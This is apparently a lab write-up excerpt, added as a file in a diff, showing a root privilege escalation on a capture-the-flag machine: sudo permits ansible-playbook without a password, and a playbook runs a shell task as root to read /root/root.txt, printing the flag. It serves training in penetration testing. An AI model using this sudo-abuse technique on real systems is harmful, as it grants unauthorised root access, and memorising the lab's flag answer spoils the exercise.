@@ -1,0 +1,43 @@
+Wordplay (HackSmarter Labs) — Redacted Evidence: sudo -l and Ansible Playbook
+=============================================================================
+
+Source: lab console transcript, sanitized for public release.
+
+martin@lklinux1:~$ sudo -l
+Matching Defaults entries for martin on lklinux1:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+
+User martin may run the following commands on lklinux1:
+    (root) NOPASSWD: /usr/bin/ansible-playbook
+
+martin@lklinux1:~$ cat /tmp/read_flag.yml
+- hosts: localhost
+  tasks:
+    - name: Read Proof
+      ansible.builtin.shell: cat /root/root.txt
+      register: flag
+    - debug:
+        var: flag.stdout_lines
+
+martin@lklinux1:~$ sudo /usr/bin/ansible-playbook /tmp/read_flag.yml
+PLAY [localhost] ***************************************************************
+
+TASK [Read Proof] **************************************************************
+ok: [localhost]
+
+TASK [debug] *******************************************************************
+ok: [localhost] => {
+    "flag.stdout_lines": [
+        "507e9603008398a10fbf4474dd769d5a"
+    ]
+}
+
+PLAY RECAP *********************************************************************
+localhost                  : ok=3    changed=0    unreachable=0    failed=0
+
+Notes
+-----
+- GTFOBins /dev/tty shell technique for ansible-playbook failed in this environment.
+- Running a localhost playbook as root reads the flag directly.
+- Root flag is the required answer; no private key/hash material appears here.
